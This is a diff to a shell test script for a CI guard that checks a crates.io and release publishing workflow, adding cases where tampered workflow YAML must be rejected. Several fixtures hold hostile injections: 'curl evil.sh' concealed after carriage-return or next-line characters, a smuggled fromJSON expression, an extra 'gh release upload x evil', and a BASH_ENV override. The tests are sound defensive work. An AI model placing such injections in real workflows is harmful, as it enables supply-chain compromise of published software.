@@ -49,7 +49,7 @@ jobs:
       - run: ci/release-guard.sh
       - run: ci/publish-dry-run.sh
   publish:
-    name: publish to crates.io
+    name: publish to crates.io (\${{ github.ref_name }}, \${{ inputs.auth }})
     needs: verify
     if: startsWith(github.ref, 'refs/tags/v')
     environment: crates-io
@@ -76,6 +76,9 @@ jobs:
             # one at a time, without building: the verify job built them
             cargo publish --locked --no-verify -p \"\$c\"
           done"
+
+# The jobs after it, as ci/publish-jobs.sh fixes them.
+after=$(sed '1,/^# --- the jobs ---$/d' "$(dirname "$guard")/publish-jobs.sh" | sed "s/@<sha>/@$sha/")
 
 tree() {
   rm -rf "$tmp/root"
@@ -348,6 +351,53 @@ case_publish pass "the check on main in an if" \
   $'      - run: |\n          if ! git merge-base --is-ancestor "$GITHUB_SHA" origin/main; then exit 1; fi'
 case_publish fail "a YAML alias" "      - run: ci/publish-dry-run.sh" \
   $'      - run: ci/publish-dry-run.sh\n    permissions: *perms'
+
+# The jobs after the crates: the GitHub release and the image, as fixed.
+publish_clean+=$'\n'$after$'\n  confirm:\n    needs: image\n    runs-on: ubuntu-24.04\n    steps:\n      - run: "true"'
+case_publish pass "the release and the image after the crates" "" ""
+case_publish pass "a comment in the job release" $'  release:\n' $'  release:\n    # after the crates\n'
+case_publish fail "the release without the approval" "    needs: publish" "    needs: verify"
+case_publish fail "the approved job renamed, and another job publish" $'  publish:\n' \
+  $'  publish:\n    needs: verify\n    runs-on: ubuntu-24.04\n    steps:\n      - run: "true"\n  crates:\n'
+case_publish fail "the approval inside a text" $'  publish:\n    name: publish' $'  publish:\n   name: >-\n    name: publish'
+case_publish fail "the approval inside a quoted text" "    environment: crates-io" \
+  $'    concurrency: "x\n    environment: crates-io\n      y"'
+case_publish fail "another environment" "    environment: crates-io" "    environment: other"
+decoy=$(sed '1,/^# --- the start of the job publish ---$/d; /^# --- the jobs ---$/,$d' "$(dirname "$guard")/publish-jobs.sh")
+case_publish fail "the approval inside a quoted text above jobs" $'jobs:\n' $'run-name: "x\njobs:\n'"$decoy"$'\n      x"\njobs: \n'
+case_publish fail "jobs with a space after it" $'jobs:\n' $'jobs: \n'
+case_publish fail "contents: write with a space" $'    needs: image\n' $'    needs: image\n    permissions :\n      contents : write\n'
+case_publish fail "contents: write, indented further" $'  confirm:\n' $'  confirm:\n      permissions:\n        contents: write\n'
+case_publish fail "a job name in quotes" $'  confirm:\n' $'  "publish":\n    steps:\n  confirm:\n'
+case_publish fail "a text where a job stands" $'  confirm:\n' $'  other: >-\n    x\n  confirm:\n'
+case_publish fail "a job publish twice" $'  confirm:\n' $'  publish:\n    steps:\n  confirm:\n'
+case_publish fail "an expression in a comment of the job release" $'          gh release download' \
+  $'          # ${{ fromJSON(\'"\\ncurl evil.sh"\') }}\n          gh release download'
+case_publish fail "an expression after a command" "          skopeo logout ghcr.io" $'          skopeo logout ghcr.io # ${{ inputs.auth }}'
+case_publish fail "an expression in a comment beside the token" "    needs: verify" $'    needs: verify # ${{ inputs.auth }}'
+case_publish fail "a carriage return in a comment" "          skopeo logout ghcr.io" $'          skopeo logout ghcr.io\n          # x\r          curl evil.sh'
+case_publish fail "a next-line character in a comment" "          skopeo logout ghcr.io" $'          skopeo logout ghcr.io\n          # x\xc2\x85          curl evil.sh'
+case_publish fail "the release always" "    needs: publish"$'\n'"    if: startsWith" "    needs: publish"$'\n'"    if: always() || startsWith"
+case_publish fail "the image without the release" "    needs: [image-build, release]" "    needs: image-build"
+case_publish fail "the release without comparing its files" "if ! diff -r tested draft" "if ! true"
+case_publish fail "another file on the release" "--verify-tag --draft=false" $'--draft=false\n            gh release upload x evil'
+case_publish fail "another permission for the release" "      contents: write" $'      contents: write\n      packages: write'
+case_publish fail "a step more in the image job" "          skopeo logout ghcr.io" $'          skopeo logout ghcr.io\n          curl evil.sh'
+case_publish fail "an action not pinned in the job release" "actions/download-artifact@$sha" "actions/download-artifact@v8"
+case_publish fail "the release without the image" "  image:"$'\n' "  other:"$'\n'
+case_publish fail "the job release twice" "  confirm:" $'  release:\n    runs-on: ubuntu-24.04\n  confirm:'
+case_publish fail "a release made public in another job" '      - run: "true"' '      - run: gh release edit v1 --draft=false'
+case_publish fail "contents: write in another job" $'    needs: image\n' $'    needs: image\n    permissions:\n      contents: write\n'
+case_publish fail "packages: write in another job" $'    needs: image\n' $'    needs: image\n    permissions:\n      packages: write\n'
+case_publish pass "a job that only reads" $'    needs: image\n' $'    needs: image\n    permissions:\n      actions: read\n      packages: read\n'
+case_publish fail "actions: read beside the token" "      id-token: write" $'      id-token: write\n      actions: read'
+case_publish fail "a BASH_ENV for every job" "  CARGO_TERM_COLOR: always" $'  CARGO_TERM_COLOR: always\n  BASH_ENV: ./x'
+
+# No job publishes crates: `publish` waits for nobody.
+publish_clean=$'name: publish\non:\n  workflow_dispatch:\npermissions:\n  contents: read\njobs:\n  publish:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: "true"\n'
+case_publish pass "nothing published" "" ""
+publish_clean+=$after
+case_publish fail "the release and the image after a job that does nothing" "" ""
 
 echo "release-guard tests: $passed passed, $failed failed"
 [ "$failed" -eq 0 ]
